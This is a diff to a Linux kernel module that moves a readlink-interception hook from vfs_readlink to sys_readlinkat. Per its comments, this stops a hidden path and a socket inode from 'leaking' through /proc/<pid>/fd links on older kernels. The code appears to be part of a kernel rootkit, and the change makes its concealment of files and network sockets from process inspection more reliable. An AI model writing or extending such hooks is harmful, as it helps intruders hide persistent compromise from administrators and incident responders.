@@ -159,8 +159,24 @@ static int nch_rl_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
     return 0;
 }
 
+/* 3.10/4.4 call inode->i_op->readlink straight from sys_readlinkat —
+ * vfs_readlink is never on that path (it serves nfs/overlay only), so the
+ * vfs_readlink kretprobe never fires for /proc/<pid>/fd links there and
+ * both the hidden-path target (C13e) and the socket:[ino] target (C28)
+ * leak. Hook sys_readlinkat itself: entry saves the user buffer
+ * (arg3=buf in dx, arg4=bufsiz in cx — different ABI from vfs_readlink),
+ * ret reuses nch_rl_ret. */
+static int nch_rl_sys_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+    struct nch_readlink_ctx *d = (struct nch_readlink_ctx *)ri->data;
+
+    d->buffer = (char __user *)regs->dx;
+    d->bufsiz = (int)regs->cx;
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
-    KHOOK_KRET("vfs_readlink", nch_rl_entry, nch_rl_ret,
+    KHOOK_KRET("sys_readlinkat", nch_rl_sys_entry, nch_rl_ret,
                sizeof(struct nch_readlink_ctx)),
 };
 #endif
